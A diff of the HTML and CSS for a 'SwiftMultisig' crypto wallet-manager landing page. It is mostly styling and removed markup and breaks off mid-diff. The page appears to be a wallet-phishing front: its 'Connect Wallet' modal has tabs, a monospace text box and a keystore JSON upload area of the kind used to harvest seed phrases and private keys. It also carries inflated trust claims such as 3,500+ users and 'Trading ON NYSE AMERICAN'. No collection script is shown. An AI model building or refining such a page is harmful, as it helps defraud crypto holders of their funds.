@@ -1,916 +1,812 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
-    <title>SwiftMultisig | Multisig Wallet Manager</title>
-    <link href="https://fonts.googleapis.com/css2?family=Inter:opsz,wght@14..32,300;14..32,400;14..32,500;14..32,600;14..32,700;14..32,800&display=swap" rel="stylesheet">
-    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
-    <style>
-* {
-    margin: 0;
-    padding: 0;
-    box-sizing: border-box;
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>SwiftMultisig — Finance, Digital Tracker & Analyzer for Multisig Wallets</title>
+<meta name="description" content="SwiftMultisig — Track, analyze and secure all of your multisig wallets. Join 3500+ users managing crypto with confidence." />
+<meta property="og:title" content="Manage your Crypto Wallets with Confidence" />
+<meta property="og:description" content="SwiftMultisig — A web3 application that lets you track, analyze and secure all of your multisig wallets." />
+<meta property="og:type" content="website" />
+
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800;900&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css" />
+
+<style>
+:root{
+  --bg-0:#070b18;
+  --bg-1:#0d1428;
+  --bg-2:#131c36;
+  --line:rgba(120,150,255,.15);
+  --line-strong:rgba(120,150,255,.35);
+  --txt:#eaf0ff;
+  --txt-dim:rgba(234,240,255,.65);
+  --brand:#6d5cff;
+  --brand-2:#3b82f6;
+  --brand-3:#a855f7;
+  --grad:linear-gradient(135deg,#6d5cff 0%,#3b82f6 50%,#a855f7 100%);
+  --grad-soft:linear-gradient(135deg,rgba(109,92,255,.15),rgba(59,130,246,.08));
+  --radius:20px;
+  --shadow:0 20px 60px -20px rgba(59,130,246,.35);
+  --shadow-sm:0 8px 30px -10px rgba(59,130,246,.25);
+  --ease:cubic-bezier(.22,1,.36,1);
+}
+*{margin:0;padding:0;box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{
+  font-family:'Inter',-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,sans-serif;
+  background:var(--bg-0);
+  color:var(--txt);
+  line-height:1.6;
+  overflow-x:hidden;
+  -webkit-font-smoothing:antialiased;
 }
 
-body {
-    font-family: 'Inter', sans-serif;
-    background: linear-gradient(135deg, #0a0c1a 0%, #0f172a 100%);
-    color: #ffffff;
-    min-height: 100vh;
+/* Animated background orbs */
+.bg-orbs{position:fixed;inset:0;z-index:-1;overflow:hidden;pointer-events:none}
+.orb{position:absolute;border-radius:50%;filter:blur(90px);opacity:.45;animation:float 18s ease-in-out infinite}
+.orb.o1{width:520px;height:520px;background:#6d5cff;top:-140px;left:-120px}
+.orb.o2{width:480px;height:480px;background:#3b82f6;top:30%;right:-160px;animation-delay:-6s}
+.orb.o3{width:420px;height:420px;background:#a855f7;bottom:-160px;left:30%;animation-delay:-12s}
+@keyframes float{0%,100%{transform:translate(0,0) scale(1)}33%{transform:translate(40px,-30px) scale(1.06)}66%{transform:translate(-30px,20px) scale(.96)}}
+
+.container{max-width:1200px;margin:0 auto;padding:0 24px}
+
+/* ============ NAVBAR ============ */
+.navbar{
+  position:sticky;top:0;z-index:900;
+  backdrop-filter:blur(16px);-webkit-backdrop-filter:blur(16px);
+  background:rgba(7,11,24,.65);
+  border-bottom:1px solid var(--line);
+  transition:all .35s var(--ease);
+}
+.navbar.scrolled{background:rgba(7,11,24,.85);box-shadow:0 10px 40px -20px rgba(0,0,0,.8)}
+.nav-inner{display:flex;align-items:center;justify-content:space-between;padding:16px 0;gap:20px;flex-wrap:wrap}
+.logo{
+  display:flex;align-items:center;gap:10px;cursor:pointer;
+  font-weight:800;font-size:1.35rem;letter-spacing:-.02em;
+  background:linear-gradient(135deg,#fff 0%,#9bb4ff 100%);
+  -webkit-background-clip:text;background-clip:text;color:transparent;
+}
+.logo i{
+  background:var(--grad);-webkit-background-clip:text;background-clip:text;color:transparent;
+  font-size:1.5rem;filter:drop-shadow(0 0 12px rgba(109,92,255,.5));
+}
+.logo span{background:var(--grad);-webkit-background-clip:text;background-clip:text;color:transparent}
+
+.nav-links{display:flex;align-items:center;gap:28px;flex-wrap:wrap}
+.nav-links a{
+  color:var(--txt-dim);text-decoration:none;font-size:.95rem;font-weight:500;
+  position:relative;transition:color .25s var(--ease);cursor:pointer;
+}
+.nav-links a::after{
+  content:'';position:absolute;left:0;bottom:-6px;height:2px;width:0;
+  background:var(--grad);border-radius:2px;transition:width .3s var(--ease);
+}
+.nav-links a:hover{color:#fff}
+.nav-links a:hover::after{width:100%}
+
+/* ============ BUTTONS ============ */
+.btn{
+  display:inline-flex;align-items:center;justify-content:center;gap:10px;
+  padding:13px 28px;border-radius:50px;border:none;cursor:pointer;
+  font-family:inherit;font-weight:600;font-size:.95rem;color:#fff;
+  background:var(--grad);background-size:200% 200%;
+  transition:all .35s var(--ease);position:relative;overflow:hidden;
+  box-shadow:0 8px 24px -8px rgba(109,92,255,.55);
+  text-decoration:none;
+}
+.btn:hover{transform:translateY(-2px);box-shadow:0 14px 34px -10px rgba(109,92,255,.7);background-position:100% 0}
+.btn:active{transform:translateY(0)}
+.btn-ghost{
+  background:rgba(109,92,255,.1);border:1px solid var(--line-strong);color:var(--txt);
+  box-shadow:none;
+}
+.btn-ghost:hover{background:rgba(109,92,255,.2);box-shadow:var(--shadow-sm)}
+.btn-block{width:100%}
+.btn-lg{padding:16px 36px;font-size:1rem}
+
+/* ============ HERO ============ */
+.hero{padding:90px 0 60px;position:relative}
+.hero-grid{display:grid;grid-template-columns:1.15fr .85fr;gap:56px;align-items:center}
+.hero-badge{
+  display:inline-flex;align-items:center;gap:8px;
+  padding:8px 16px;border-radius:50px;font-size:.8rem;font-weight:600;
+  background:rgba(109,92,255,.12);border:1px solid var(--line-strong);
+  color:#c9d6ff;margin-bottom:24px;letter-spacing:.02em;
+}
+.hero-badge .dot{width:8px;height:8px;border-radius:50%;background:#22e39a;box-shadow:0 0 0 0 rgba(34,227,154,.6);animation:pulse 2s infinite}
+@keyframes pulse{0%{box-shadow:0 0 0 0 rgba(34,227,154,.6)}70%{box-shadow:0 0 0 10px rgba(34,227,154,0)}100%{box-shadow:0 0 0 0 rgba(34,227,154,0)}}
+
+.hero h1{
+  font-size:clamp(2.2rem,4.6vw,3.75rem);font-weight:800;line-height:1.1;letter-spacing:-.03em;
+  margin-bottom:22px;
+  background:linear-gradient(135deg,#fff 20%,#8ea9ff 80%);
+  -webkit-background-clip:text;background-clip:text;color:transparent;
+  opacity:0;transform:translateY(24px);animation:fadeUp .9s var(--ease) .1s forwards;
+}
+.hero h1 .grad{background:var(--grad);-webkit-background-clip:text;background-clip:text;color:transparent}
+.hero-sub{
+  font-size:1.08rem;color:var(--txt-dim);max-width:540px;margin-bottom:32px;
+  opacity:0;transform:translateY(24px);animation:fadeUp .9s var(--ease) .25s forwards;
+}
+.hero-cta{display:flex;gap:14px;flex-wrap:wrap;opacity:0;transform:translateY(24px);animation:fadeUp .9s var(--ease) .4s forwards}
+.hero-stats{display:flex;gap:36px;margin-top:44px;flex-wrap:wrap;opacity:0;transform:translateY(24px);animation:fadeUp .9s var(--ease) .55s forwards}
+.stat b{display:block;font-size:1.6rem;font-weight:800;background:var(--grad);-webkit-background-clip:text;background-clip:text;color:transparent}
+.stat span{font-size:.82rem;color:var(--txt-dim)}
+
+@keyframes fadeUp{to{opacity:1;transform:translateY(0)}}
+
+/* Hero card */
+.hero-card{
+  background:linear-gradient(160deg,rgba(19,28,54,.9),rgba(13,20,40,.6));
+  border:1px solid var(--line-strong);border-radius:28px;padding:36px;
+  box-shadow:var(--shadow);position:relative;overflow:hidden;
+  opacity:0;transform:translateY(30px) scale(.98);animation:fadeUp .9s var(--ease) .35s forwards;
+}
+.hero-card::before{
+  content:'';position:absolute;top:-1px;left:20%;right:20%;height:1px;
+  background:linear-gradient(90deg,transparent,#6d5cff,transparent);
+}
+.hero-card-icon{
+  width:64px;height:64px;border-radius:18px;display:grid;place-items:center;
+  background:var(--grad-soft);border:1px solid var(--line-strong);
+  font-size:1.7rem;color:#9bb4ff;margin-bottom:22px;
+  animation:floatY 4s ease-in-out infinite;
+}
+@keyframes floatY{0%,100%{transform:translateY(0)}50%{transform:translateY(-8px)}}
+.hero-card h3{font-size:1.35rem;margin-bottom:10px;letter-spacing:-.01em}
+.hero-card p{color:var(--txt-dim);font-size:.92rem;margin-bottom:24px}
+.hero-card .mini-row{display:flex;align-items:center;gap:12px;padding:12px 0;border-top:1px solid var(--line);font-size:.85rem;color:var(--txt-dim)}
+.hero-card .mini-row i{color:#22e39a}
+
+/* ============ SECTIONS ============ */
+section{padding:70px 0;position:relative}
+.section-head{text-align:center;max-width:640px;margin:0 auto 48px}
+.eyebrow{
+  display:inline-block;font-size:.78rem;font-weight:700;letter-spacing:.12em;text-transform:uppercase;
+  color:#9bb4ff;margin-bottom:12px;
+}
+.section-title{font-size:clamp(1.8rem,3.4vw,2.6rem);font-weight:800;letter-spacing:-.02em;margin-bottom:14px}
+.section-sub{color:var(--txt-dim);font-size:1.02rem}
+
+/* feature grid */
+.grid{display:grid;gap:24px}
+.grid-3{grid-template-columns:repeat(auto-fit,minmax(280px,1fr))}
+.grid-2{grid-template-columns:repeat(auto-fit,minmax(320px,1fr))}
+
+.card{
+  background:linear-gradient(160deg,rgba(19,28,54,.8),rgba(13,20,40,.5));
+  border:1px solid var(--line);border-radius:var(--radius);
+  padding:32px;transition:all .4s var(--ease);position:relative;overflow:hidden;
+  opacity:0;transform:translateY(28px);
+}
+.card.in{opacity:1;transform:translateY(0)}
+.card::after{
+  content:'';position:absolute;inset:0;border-radius:inherit;pointer-events:none;
+  background:radial-gradient(500px circle at var(--mx,50%) var(--my,0%),rgba(109,92,255,.15),transparent 40%);
+  opacity:0;transition:opacity .4s;
+}
+.card:hover{transform:translateY(-6px);border-color:var(--line-strong);box-shadow:var(--shadow-sm)}
+.card:hover::after{opacity:1}
+.card-icon{
+  width:56px;height:56px;border-radius:16px;display:grid;place-items:center;
+  background:var(--grad-soft);border:1px solid var(--line-strong);
+  font-size:1.4rem;color:#9bb4ff;margin-bottom:20px;
+}
+.card h3{font-size:1.2rem;margin-bottom:10px;letter-spacing:-.01em}
+.card p{color:var(--txt-dim);font-size:.92rem}
+
+/* buy crypto / payment */
+.pay-wrap{
+  background:var(--grad-soft);border:1px solid var(--line-strong);border-radius:28px;
+  padding:56px 40px;text-align:center;position:relative;overflow:hidden;
+}
+.pay-wrap::before{
+  content:'';position:absolute;inset:0;background:
+    radial-gradient(600px circle at 20% 0%,rgba(109,92,255,.18),transparent 50%),
+    radial-gradient(600px circle at 80% 100%,rgba(168,85,247,.15),transparent 50%);
+  pointer-events:none;
+}
+.pay-wrap h2{font-size:clamp(1.6rem,3vw,2.3rem);margin-bottom:12px;position:relative;letter-spacing:-.02em}
+.pay-wrap p{color:var(--txt-dim);max-width:560px;margin:0 auto 32px;position:relative}
+.pay-methods{display:flex;gap:18px;justify-content:center;flex-wrap:wrap;margin-bottom:32px;position:relative}
+.pay-method{
+  display:flex;flex-direction:column;align-items:center;gap:10px;
+  padding:20px 24px;border-radius:16px;min-width:120px;
+  background:rgba(7,11,24,.5);border:1px solid var(--line);
+  transition:all .3s var(--ease);
+}
+.pay-method:hover{transform:translateY(-4px);border-color:var(--line-strong);background:rgba(109,92,255,.1)}
+.pay-method i{font-size:1.7rem;color:#9bb4ff}
+.pay-method span{font-size:.82rem;color:var(--txt-dim);font-weight:500}
+
+/* testimonials */
+.testi-card{
+  background:linear-gradient(160deg,rgba(19,28,54,.8),rgba(13,20,40,.5));
+  border:1px solid var(--line);border-radius:var(--radius);padding:30px;
+  transition:all .4s var(--ease);opacity:0;transform:translateY(28px);
+}
+.testi-card.in{opacity:1;transform:translateY(0)}
+.testi-card:hover{transform:translateY(-6px);border-color:var(--line-strong);box-shadow:var(--shadow-sm)}
+.testi-card .stars{color:#ffce54;font-size:.85rem;margin-bottom:14px;letter-spacing:2px}
+.testi-card p{color:var(--txt-dim);font-size:.94rem;margin-bottom:20px}
+.testi-author{display:flex;align-items:center;gap:12px}
+.avatar{
+  width:44px;height:44px;border-radius:50%;display:grid;place-items:center;
+  background:var(--grad);font-weight:700;font-size:.9rem;color:#fff;
+}
+.testi-author b{display:block;font-size:.9rem}
+.testi-author span{font-size:.78rem;color:var(--txt-dim)}
+
+/* footer */
+footer{
+  border-top:1px solid var(--line);padding:48px 0 32px;margin-top:40px;
+  background:rgba(7,11,24,.6);
+}
+.footer-grid{display:flex;justify-content:space-between;gap:32px;flex-wrap:wrap;margin-bottom:32px}
+.footer-brand{max-width:320px}
+.footer-brand p{color:var(--txt-dim);font-size:.88rem;margin-top:12px}
+.footer-links{display:flex;gap:56px;flex-wrap:wrap}
+.footer-col h4{font-size:.82rem;text-transform:uppercase;letter-spacing:.1em;color:#9bb4ff;margin-bottom:14px}
+.footer-col a{display:block;color:var(--txt-dim);text-decoration:none;font-size:.9rem;margin-bottom:10px;transition:color .2s;cursor:pointer}
+.footer-col a:hover{color:#fff}
+.footer-bottom{border-top:1px solid var(--line);padding-top:24px;text-align:center;color:var(--txt-dim);font-size:.82rem}
+
+/* ============ MODALS ============ */
+.modal-overlay{
+  position:fixed;inset:0;z-index:1000;display:none;
+  background:rgba(3,6,16,.75);backdrop-filter:blur(10px);-webkit-backdrop-filter:blur(10px);
+  padding:24px;overflow-y:auto;
+}
+.modal-overlay.open{display:flex;align-items:flex-start;justify-content:center;animation:overlayIn .3s ease}
+@keyframes overlayIn{from{opacity:0}to{opacity:1}}
+.modal-box{
+  background:linear-gradient(160deg,#131c36,#0b1124);
+  border:1px solid var(--line-strong);border-radius:24px;
+  width:100%;max-width:520px;margin:40px auto;padding:32px;
+  box-shadow:0 30px 80px -20px rgba(0,0,0,.9);
+  animation:modalIn .4s var(--ease);
+  position:relative;
+}
+@keyframes modalIn{from{opacity:0;transform:translateY(20px) scale(.97)}to{opacity:1;transform:translateY(0) scale(1)}}
+.modal-head{display:flex;align-items:center;justify-content:space-between;margin-bottom:24px}
+.modal-head h2{font-size:1.25rem;letter-spacing:-.01em}
+.close-btn{
+  background:rgba(255,255,255,.06);border:1px solid var(--line);color:var(--txt);
+  width:36px;height:36px;border-radius:50%;cursor:pointer;font-size:1.1rem;
+  display:grid;place-items:center;transition:all .25s;
+}
+.close-btn:hover{background:rgba(239,68,68,.15);border-color:rgba(239,68,68,.4);color:#ff8080;transform:rotate(90deg)}
+
+.wallet-grid{display:grid;grid-template-columns:1fr 1fr;gap:10px;max-height:min(58vh,420px);overflow-y:auto;padding-right:6px}
+.wallet-grid::-webkit-scrollbar{width:6px}
+.wallet-grid::-webkit-scrollbar-thumb{background:var(--brand);border-radius:10px}
+.wallet-grid::-webkit-scrollbar-track{background:rgba(255,255,255,.04);border-radius:10px}
+.wallet-option{
+  display:flex;align-items:center;gap:12px;padding:14px;cursor:pointer;
+  background:rgba(109,92,255,.06);border:1px solid var(--line);border-radius:14px;
+  transition:all .25s var(--ease);text-align:left;
+}
+.wallet-option:hover{background:rgba(109,92,255,.15);border-color:var(--line-strong);transform:translateX(3px)}
+.wallet-option i{font-size:1.2rem;color:#9bb4ff;width:22px;text-align:center;flex-shrink:0}
+.wallet-option strong{display:block;font-size:.85rem;line-height:1.2}
+.wallet-option small{font-size:.72rem;color:var(--txt-dim)}
+
+/* Tabs */
+.tabs{display:flex;gap:8px;background:rgba(7,11,24,.5);padding:6px;border-radius:14px;margin-bottom:22px;border:1px solid var(--line)}
+.tab{
+  flex:1;padding:10px;border-radius:10px;background:transparent;border:none;cursor:pointer;
+  color:var(--txt-dim);font-family:inherit;font-weight:600;font-size:.85rem;
+  transition:all .25s var(--ease);
+}
+.tab.active{background:var(--grad);color:#fff;box-shadow:0 6px 18px -6px rgba(109,92,255,.6)}
+.panel{display:none;animation:fadeUp .3s var(--ease)}
+.panel.active{display:block}
+
+.field{
+  width:100%;padding:14px 16px;border-radius:12px;border:1px solid var(--line);
+  background:rgba(7,11,24,.6);color:#fff;font-family:inherit;font-size:.92rem;
+  transition:all .25s;margin-bottom:14px;
+}
+.field:focus{outline:none;border-color:var(--brand);box-shadow:0 0 0 4px rgba(109,92,255,.15)}
+textarea.field{resize:vertical;min-height:110px;font-family:'SF Mono',monospace;font-size:.85rem;line-height:1.6}
+.field::placeholder{color:rgba(234,240,255,.35)}
+
+.upload-area{
+  border:2px dashed var(--line-strong);border-radius:14px;padding:34px 20px;
+  text-align:center;cursor:pointer;transition:all .25s;margin-bottom:14px;
+  background:rgba(109,92,255,.04);
+}
+.upload-area:hover{background:rgba(109,92,255,.1);border-color:var(--brand)}
+.upload-area i{font-size:2rem;color:#9bb4ff;margin-bottom:10px;display:block}
+.upload-area p{color:var(--txt-dim);font-size:.85rem}
+.upload-area .filename{color:#22e39a;font-weight:600;font-size:.9rem;margin-top:6px}
+
+.spinner{display:inline-block;width:16px;height:16px;border:2px solid rgba(255,255,255,.3);border-top-color:#fff;border-radius:50%;animation:spin .7s linear infinite}
+@keyframes spin{to{transform:rotate(360deg)}}
+
+/* toast */
+.toast{
+  position:fixed;bottom:24px;right:24px;z-index:2000;
+  padding:14px 22px;border-radius:14px;font-size:.9rem;font-weight:500;
+  background:#10b981;color:#fff;box-shadow:0 12px 40px -10px rgba(16,185,129,.6);
+  display:none;max-width:340px;animation:toastIn .35s var(--ease);
+}
+.toast.error{background:#ef4444;box-shadow:0 12px 40px -10px rgba(239,68,68,.6)}
+.toast.show{display:block}
+@keyframes toastIn{from{opacity:0;transform:translateY(20px)}to{opacity:1;transform:translateY(0)}}
+
+/* reveal */
+.reveal{opacity:0;transform:translateY(28px);transition:opacity .7s var(--ease),transform .7s var(--ease)}
+.reveal.in{opacity:1;transform:translateY(0)}
+
+/* ============ RESPONSIVE ============ */
+@media(max-width:900px){
+  .hero-grid{grid-template-columns:1fr;gap:40px}
+  .hero{padding:60px 0 40px}
+  .hero-card{order:-1}
+}
+@media(max-width:768px){
+  .nav-inner{padding:14px 0}
+  .nav-links{gap:16px;width:100%;justify-content:center;order:3;padding-top:8px}
+  .nav-links a{font-size:.85rem}
+  .logo{font-size:1.15rem}
+  .wallet-grid{grid-template-columns:1fr}
+  .hero-stats{gap:24px}
+  .pay-wrap{padding:40px 22px}
+  .modal-box{padding:24px;margin:20px auto;border-radius:20px}
+  section{padding:50px 0}
+  .footer-links{gap:32px}
+}
+@media(max-width:480px){
+  .container{padding:0 16px}
+  .hero h1{font-size:2rem}
+  .btn{padding:12px 22px;font-size:.88rem}
+  .tabs{flex-direction:column}
+  .toast{left:16px;right:16px;bottom:16px;max-width:none}
 }
 
-
-.container {
-    max-width: 1200px;
-    margin: 0 auto;
-    padding: 0 24px;
-}
-
-
-.navbar {
-    display: flex;
-    justify-content: space-between;
-    align-items: center;
-    padding: 24px 0;
-    flex-wrap: wrap;
-    gap: 20px;
-    border-bottom: 1px solid rgba(59,130,246,0.2);
-}
-
-.logo {
-    font-size: 1.8rem;
-    font-weight: 800;
-    background: linear-gradient(135deg, #fff, #60a5fa);
-    -webkit-background-clip: text;
-    color: transparent;
-    cursor: pointer;
-}
-
-.logo span {
-    background: linear-gradient(135deg, #60a5fa, #a855f7);
-    -webkit-background-clip: text;
-    color: transparent;
-}
-
-.nav-links {
-    display: flex;
-    gap: 32px;
-    align-items: center;
-    flex-wrap: wrap;
-}
-
-.nav-links a {
-    color: rgba(255,255,255,0.8);
-    text-decoration: none;
-    cursor: pointer;
-    transition: color 0.2s;
-}
-
-.nav-links a:hover {
-    color: #60a5fa;
-}
-
-
-.btn-connect {
-    background: linear-gradient(135deg, #3b82f6, #8b5cf6);
-    color: white;
-    border: none;
-    padding: 12px 28px;
-    border-radius: 40px;
-    font-weight: 600;
-    cursor: pointer;
-    transition: transform 0.2s;
-}
-
-.btn-connect:hover {
-    transform: translateY(-2px);
-}
-
-
-.page {
-    display: none;
-    animation: fadeIn 0.3s ease;
-}
-
-.page.active {
-    display: block;
-}
-
-@keyframes fadeIn {
-    from { opacity: 0; transform: translateY(10px); }
-    to { opacity: 1; transform: translateY(0); }
-}
-
-
-.hero {
-    display: flex;
-    flex-wrap: wrap;
-    gap: 48px;
-    padding: 60px 0;
-    align-items: center;
-}
-
-.hero-left {
-    flex: 1;
-    min-width: 280px;
-}
-
-.hero-left h1 {
-    font-size: 3rem;
-    font-weight: 800;
-    line-height: 1.2;
-    background: linear-gradient(135deg, #fff, #60a5fa);
-    -webkit-background-clip: text;
-    color: transparent;
-    margin-bottom: 24px;
-}
-
-.hero-right {
-    flex: 1;
-    background: rgba(15,23,42,0.6);
-    backdrop-filter: blur(10px);
-    border-radius: 32px;
-    padding: 48px;
-    text-align: center;
-    border: 1px solid rgba(59,130,246,0.3);
-}
-
-
-.badge-group {
-    display: flex;
-    gap: 16px;
-    flex-wrap: wrap;
-    margin: 32px 0;
-}
-
-.badge {
-    background: rgba(59,130,246,0.1);
-    backdrop-filter: blur(10px);
-    padding: 12px 20px;
-    border-radius: 60px;
-    border: 1px solid rgba(59,130,246,0.3);
-    cursor: pointer;
-    transition: all 0.2s;
-}
-
-.badge:hover {
-    background: rgba(59,130,246,0.2);
-    transform: translateY(-2px);
-}
-
-
-.buy-crypto-section,
-.trading-section {
-    background: rgba(15,23,42,0.6);
-    backdrop-filter: blur(10px);
-    border-radius: 32px;
-    padding: 48px;
-    margin: 60px 0;
-    text-align: center;
-    border: 1px solid rgba(59,130,246,0.2);
-}
-
-
-.payment-methods {
-    display: flex;
-    justify-content: center;
-    gap: 40px;
-    flex-wrap: wrap;
-    margin: 32px 0;
-}
-
-.payment-method {
-    display: flex;
-    flex-direction: column;
-    align-items: center;
-    gap: 8px;
-}
-
-.payment-method i {
-    font-size: 2rem;
-    color: #60a5fa;
-}
-
-
-.feature-grid,
-.testimonials-grid {
-    display: grid;
-    grid-template-columns: repeat(auto-fit, minmax(300px, 1fr));
-    gap: 32px;
-    margin: 48px 0;
-}
-
-.feature-card,
-.testimonial-card {
-    background: rgba(15,23,42,0.6);
-    backdrop-filter: blur(10px);
-    border-radius: 24px;
-    padding: 32px;
-    text-align: center;
-    border: 1px solid rgba(59,130,246,0.2);
-    transition: transform 0.2s;
-}
-
-.feature-card:hover,
-.testimonial-card:hover {
-    transform: translateY(-4px);
-    border-color: #3b82f6;
-}
-
-
-.modal,
-.input-modal {
-    position: fixed;
-    inset: 0;
-    background: rgba(0,0,0,0.8);
-    backdrop-filter: blur(8px);
-    z-index: 1000;
-    display: none;
-    justify-content: center;
-    align-items: center;
-    overflow-y: auto;
-}
-
-
-.modal-content,
-.input-modal-content {
-    background: linear-gradient(135deg, #1e293b, #0f172a);
-    border-radius: 32px;
-    padding: 40px;
-    max-width: 500px;
-    width: 90%;
-    border: 1px solid rgba(59,130,246,0.3);
-    max-height: 90vh;
-    display: flex;
-    flex-direction: column;
-}
-
-
-.modal-header {
-    display: flex;
-    justify-content: space-between;
-    align-items: center;
-    margin-bottom: 24px;
-}
-
-.close-modal {
-    background: none;
-    border: none;
-    font-size: 28px;
-    color: white;
-    cursor: pointer;
-}
-
-
-.quick-methods {
-    display: flex;
-    gap: 12px;
-    margin-bottom: 28px;
-    flex-wrap: wrap;
-    justify-content: space-between;
-}
-
-.quick-method-btn {
-    flex: 1;
-    background: rgba(255,255,255,0.05);
-    border: 1px solid rgba(59,130,246,0.4);
-    border-radius: 40px;
-    padding: 12px 8px;
-    font-weight: 600;
-    cursor: pointer;
-    transition: all 0.2s;
-    color: white;
-    display: flex;
-    align-items: center;
-    justify-content: center;
-    gap: 8px;
-    font-size: 0.9rem;
-    text-align: center;
-}
-
-.quick-method-btn i {
-    font-size: 1.1rem;
-}
-
-.quick-method-btn:hover {
-    background: rgba(59,130,246,0.2);
-    transform: translateY(-2px);
-    border-color: #60a5fa;
-}
-
-.wallet-options {
-    display: grid;
-    grid-template-columns: 1fr 1fr;
-    gap: 12px;
-    max-height: 280px;
-    overflow-y: auto;
-    padding-right: 6px;
-}
-
-.wallet-option {
-    background: rgba(59,130,246,0.1);
-    border: 1px solid rgba(59,130,246,0.3);
-    border-radius: 16px;
-    padding: 12px;
-    cursor: pointer;
-    transition: all 0.2s;
-    display: flex;
-    align-items: center;
-    gap: 12px;
-}
-
-.wallet-option:hover {
-    background: rgba(59,130,246,0.2);
-    transform: translateX(4px);
-}
-
-
-.wallet-options::-webkit-scrollbar {
-    width: 6px;
-}
-.wallet-options::-webkit-scrollbar-thumb {
-    background: #3b82f6;
-    border-radius: 10px;
-}
-
-
-textarea,
-input {
-    width: 100%;
-    padding: 14px;
-    border: 1px solid rgba(59,130,246,0.3);
-    border-radius: 12px;
-    background: rgba(0,0,0,0.3);
-    color: white;
-    font-family: monospace;
-    margin: 16px 0;
-}
-
-
-.json-upload-area {
-    border: 2px dashed rgba(59,130,246,0.3);
-    border-radius: 12px;
-    padding: 32px;
-    text-align: center;
-    cursor: pointer;
-    margin: 16px 0;
-}
-
-
-.submit-input-btn {
-    width: 100%;
-    background: linear-gradient(135deg, #3b82f6, #8b5cf6);
-    color: white;
-    border: none;
-    padding: 14px;
-    border-radius: 40px;
-    font-weight: 700;
-    cursor: pointer;
-    margin-top: 24px;
-}
-
-
-.toast {
-    position: fixed;
-    bottom: 24px;
-    right: 24px;
-    background: #10b981;
-    color: white;
-    padding: 12px 24px;
-    border-radius: 40px;
-    display: none;
-    z-index: 1200;
-}
-
-.toast.error {
-    background: #ef4444;
-}
-
-
-footer {
-    text-align: center;
-    padding: 40px 0;
-    border-top: 1px solid rgba(59,130,246,0.2);
-    color: rgba(255,255,255,0.7);
-}
-
-
-.input-method-tabs {
-    display: flex;
-    gap: 12px;
-    margin-bottom: 24px;
-    border-bottom: 1px solid rgba(59,130,246,0.2);
-    padding-bottom: 12px;
-}
-
-.method-tab {
-    background: none;
-    border: none;
-    color: rgba(255,255,255,0.6);
-    padding: 8px 16px;
-    cursor: pointer;
-    font-weight: 500;
-    border-radius: 40px;
-    transition: all 0.2s;
-}
-
-.method-tab.active {
-    background: rgba(59,130,246,0.2);
-    color: white;
-    border-bottom: 2px solid #60a5fa;
-}
-
-.input-panel {
-    display: none;
-}
-
-.input-panel.active {
-    display: block;
-}
-
-
-@media (max-width: 768px) {
-    .hero-left h1 {
-        font-size: 2rem;
-    }
-
-    .navbar {
-        flex-direction: column;
-        text-align: center;
-    }
-
-    .nav-links {
-        justify-content: center;
-    }
-
-    .wallet-options {
-        grid-template-columns: 1fr;
-    }
-
-    .quick-methods {
-        flex-direction: column;
-        gap: 10px;
-    }
+@media (prefers-reduced-motion: reduce){
+  *,*::before,*::after{animation-duration:.01ms!important;transition-duration:.01ms!important}
 }
 </style>
 </head>
 <body>
-<div class="container">
-    <div class="navbar">
-        <div class="logo" onclick="showPage('home')">Swift<span>Multisig</span></div>
-        <div class="nav-links">
-            <a onclick="showPage('home')">Home</a>
-            <a onclick="showPage('features')">Features</a>
-            <a onclick="showPage('testimonials')">Testimonials</a>
-            <button class="btn-connect" id="mainConnectBtn"><i class="fas fa-plug"></i> Connect Wallet</button>
-        </div>
-    </div>
 
-
-    <div id="homePage" class="page active">
-        <div class="hero">
-            <div class="hero-left">
-                <h1>Finance, Digital Tracker and Analyzer for multisig wallets</h1>
-                <div class="badge-group">
-                    <div class="badge" onclick="showPage('features')"><i class="fas fa-tools"></i> Solve multisig issues</div>
-                    <div class="badge" onclick="showPage('features')"><i class="fas fa-chart-line"></i> Millions of assets supported</div>
-                    <div class="badge" onclick="showPage('features')"><i class="fas fa-coins"></i> Stake and earn rewards</div>
-                </div>
-            </div>
-            <div class="hero-right">
-                <i class="fas fa-shield-alt" style="font-size: 3rem; color: #60a5fa;"></i>
-                <h3 style="margin: 24px 0;">Secure Multi-Signature Wallet</h3>
-                <button class="btn-connect" id="heroConnectBtn" style="width: 100%;">Get Started</button>
-            </div>
-        </div>
-
-    
-        <div class="buy-crypto-section">
-            <h2>Buy crypto with your local currency</h2>
-            <p>Start your crypto journey using your credit/debit card, bank account, Apple Pay, or Google Pay</p>
-            <div class="payment-methods">
-                <div class="payment-method"><i class="fas fa-credit-card"></i><span>Credit/Debit Card</span></div>
-                <div class="payment-method"><i class="fas fa-university"></i><span>Bank Account</span></div>
-                <div class="payment-method"><i class="fab fa-apple"></i><span>Apple Pay</span></div>
-                <div class="payment-method"><i class="fab fa-google"></i><span>Google Pay</span></div>
-            </div>
-            <div style="display: flex; gap: 16px; justify-content: center; margin-top: 24px;">
-                <button class="btn-connect" onclick="openWalletModal()" style="background: linear-gradient(135deg, #3b82f6, #8b5cf6);">
-                    <i class="fas fa-plug"></i>Purchase NOW!!!
-                </button>
-            </div>
-        </div>
-
-        <div class="trading-section">
-            <h2>Trading ON NYSE AMERICAN</h2>
-            <p>Your trusted platform for cryptocurrency trading, analysis, and insights.</p>
-            <!-- <img src="../nn.jpg" alt="" style="padding-top: 20px;"> -->
-        </div>
-
-        <div style="margin: 60px 0;">
-            <h2 style="text-align:center; font-size:2rem; margin-bottom:40px;">Powerful Features</h2>
-            <div class="feature-grid">
-                <div class="feature-card"><i class="fas fa-tools"></i><h3>Solve Multisig Issues</h3><p>Automated tools to diagnose and resolve multisig wallet problems instantly.</p></div>
-                <div class="feature-card"><i class="fas fa-chart-line"></i><h3>Millions of Assets</h3><p>Support for thousands of tokens across multiple blockchains.</p></div>
